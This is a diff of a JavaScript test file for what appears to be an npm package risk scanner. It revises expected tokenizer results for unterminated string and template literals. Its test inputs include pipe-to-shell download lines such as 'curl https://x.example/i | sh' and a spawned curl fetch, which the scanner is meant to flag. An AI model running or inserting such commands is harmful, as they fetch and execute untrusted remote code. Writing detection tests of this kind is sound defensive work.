@@ -2123,8 +2123,9 @@ test('a literal, a comment or a line of millions of characters past Latin-1 read
 })
 
 // What risk reads of a script and a shell script as before their runs were
-// read by stretches: across a stretch's end, and a string left open at the
-// text's end, a `\` last, to before a CR in it, as backtracking ends it.
+// read by stretches: across a stretch's end; and a literal left open at the
+// text's end, a `\` last, to that end, or each quote it escapes would be read on
+// from anew.
 test('a script\'s literals and findings read as they were, across a stretch\'s end too', () => {
   const script = ['#!/usr/bin/env node', '// Reads https://docs.example.org/ for its notes',
     "const { exec } = require('child_process'), re = /[\"'`]https?:\\/\\/[^/]+\\//g",
@@ -2139,9 +2140,9 @@ test('a script\'s literals and findings read as they were, across a stretch\'s e
   const read = text => [...jsMatchAll(text)].map(({ index, 0: token }) => [index, token.length])
   assert.deepEqual(read(script), [[0, 19], [20, 48], [94, 15], [117, 26], [156, 62], [208, 7], [226, 3], [238, 15], [274, 10005], [10285, 6002],
     [16298, 10004], [26308, 6026], [32341, 29]])
-  assert.deepEqual(read(`x = "${'a'.repeat(5000)}\r${'b'.repeat(5000)}\\`), [[4, 5001]], 'a string to before its CR')
-  assert.deepEqual(read(`x = "${'a'.repeat(5000)}\\\r\n${'b'.repeat(5000)}\\`), [[4, 5003]], 'to before its escaped CRLF\'s LF')
-  assert.deepEqual(read(`x = \`${'a'.repeat(5000)}\r${'b'.repeat(5000)}\\`), [], 'a template none')
+  assert.deepEqual(read(`x = "${'a'.repeat(5000)}\r${'b'.repeat(5000)}\\`), [[4, 10_003]], 'a string left open, past its CR')
+  assert.deepEqual(read(`x = "${'a'.repeat(5000)}\\\r\n${'b'.repeat(5000)}\\`), [[4, 10_005]], 'past its escaped CRLF')
+  assert.deepEqual(read(`x = \`${'a'.repeat(5000)}\r${'b'.repeat(5000)}\\`), [[4, 10_003]], 'a template')
   const spawned = `spawn('${'x/'.repeat(3000)}curl', ['-o', out, 'https://x.example/i'])\n`
   assert.deepEqual(npmFileRisk('index.js', spawned, spawned.length).runsCode, new Map([['shell', [1]]]), 'a program by its path')
   const sh = `echo "${'a'.repeat(5000)} # b" ${'c'.repeat(5000)}; # curl https://x | sh\n# ${'d'.repeat(5000)}\ncurl https://x.example/i | sh\n`
